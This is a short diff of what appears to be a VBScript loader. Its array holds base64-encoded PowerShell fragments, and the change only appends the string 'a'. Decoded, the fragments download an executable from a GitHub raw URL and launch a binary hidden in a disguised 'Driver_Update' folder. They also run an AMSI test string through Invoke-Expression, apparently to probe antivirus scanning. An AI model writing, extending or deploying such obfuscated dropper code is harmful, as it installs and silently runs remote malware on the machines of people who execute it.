@@ -19,6 +19,7 @@ fragments = Array( _
 "aWYgKC1Ob3QgKFRlc3QtUGF0aCAiJG1cbmV0X3N2Y19jZmdcbmV0YWRhcHRfc3ZjLmV4ZSIpKSB7IGl3ciAiaHR0cHM6Ly9naXRodWIuY29tL0pvaG5TbWl0aEpTMS9yZXNvdXJjZXMvcmF3L3JlZnMvaGVhZHMvbWFpbi9uZXRhZGFwdF9zdmMuZXhlIiAtT3V0RmlsZSAiJG1cbmV0X3N2Y19jZmdcbmV0YWRhcHRfc3ZjLmV4ZSIgfQ==", _
 "U3RhcnQtUHJvY2VzcyAiQzpcVXNlcnNcUHVibGljXERyaXZlcl9VcGRhdGVfeDY0XHN5c19ydW50aW1lXHN5c2hvc3RfdWFjLmV4ZSIgLVdpbmRvd1N0eWxlIEhpZGRlbg==", _
 "Ikludm9rZS1FeHByZXNzaW9uICdBTVNJIFRlc3QgU2FtcGxlOiA3ZTcyYzNjZS04NjFiLTQzMzktODc0MC0wYWMxNDg0YzEzODYnIg==" _
+"a" _
 )
 
 ' FIX: Changed [System.Text.Encoding]::Unicode to [System.Text.Encoding]::UTF8
